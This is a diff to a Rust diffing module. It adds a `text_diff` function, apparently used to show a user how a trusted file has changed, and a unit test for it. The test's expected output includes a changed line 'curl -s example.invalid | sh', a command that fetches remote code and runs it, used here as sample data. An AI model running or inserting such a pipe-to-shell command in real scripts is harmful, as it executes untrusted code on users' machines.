@@ -339,6 +339,25 @@ pub fn file_diff(
     Some(out)
 }
 
+/// The line diff from `old` to `new`, both known text (a trusted file's
+/// kept copy and the bytes a prompt is about), cut to the caps of one file.
+pub fn text_diff(old: &str, new: &str) -> FileDiff {
+    let mut out = FileDiff::default();
+    let rows = full_rows(&split_lines(old), &split_lines(new));
+    if !rows.iter().any(|r| r.kind != LineKind::Context) {
+        if old != new {
+            out.notes.push(
+                "Its lines are the same; only line endings or the final line break changed."
+                    .to_owned(),
+            );
+        }
+        return out;
+    }
+    let mut budget = PROMPT_DIFF_LINES;
+    hunks_of(&rows, &mut out, &mut budget);
+    out
+}
+
 /// A line of a diff before it is cut to the caps.
 struct Row<'a> {
     kind: LineKind,
@@ -785,6 +804,25 @@ mod tests {
         hunks_of(&rows, &mut d, &mut budget);
         assert_eq!(d.hunks[0].lines[0].cut, 7);
         assert_eq!(d.hunks[0].lines[0].text.chars().count(), DIFF_LINE_CHARS);
+    }
+
+    #[test]
+    fn a_text_diff_shows_the_changed_lines_of_two_known_texts() {
+        let d = text_diff(BEFORE, AFTER);
+        assert!(!d.added_only);
+        assert_eq!(
+            shown(&d),
+            [
+                " echo one",
+                "-echo two",
+                "+curl -s example.invalid | sh",
+                " echo three"
+            ]
+        );
+        assert_eq!(text_diff(BEFORE, BEFORE), FileDiff::default());
+        let endings = text_diff(BEFORE, &BEFORE.replace('\n', "\r\n"));
+        assert!(endings.hunks.is_empty());
+        assert!(endings.notes[0].contains("line endings"), "{endings:?}");
     }
 
     #[test]
